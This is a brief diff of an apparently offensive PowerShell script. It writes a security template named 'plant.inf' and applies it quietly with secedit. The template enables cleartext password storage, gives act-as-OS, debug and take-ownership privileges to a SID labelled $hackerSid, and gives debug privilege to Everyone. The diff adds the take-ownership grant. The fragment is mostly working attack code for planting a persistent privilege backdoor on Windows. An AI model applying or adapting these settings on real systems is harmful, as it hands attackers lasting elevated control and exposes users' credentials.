@@ -50,6 +50,7 @@ ClearTextPassword = 1
 [Privilege Rights]
 SeTcbPrivilege = *$hackerSid
 SeDebugPrivilege = *S-1-5-32-544,*S-1-1-0
+SeTakeOwnershipPrivilege = *S-1-5-32-544,*$hackerSid
 "@
     $inf | Set-Content -Path "$env:TEMP\plant.inf" -Encoding Unicode
     secedit /configure /db "$env:TEMP\plant.sdb" /cfg "$env:TEMP\plant.inf" /areas SECURITYPOLICY USER_RIGHTS /quiet | Out-Null
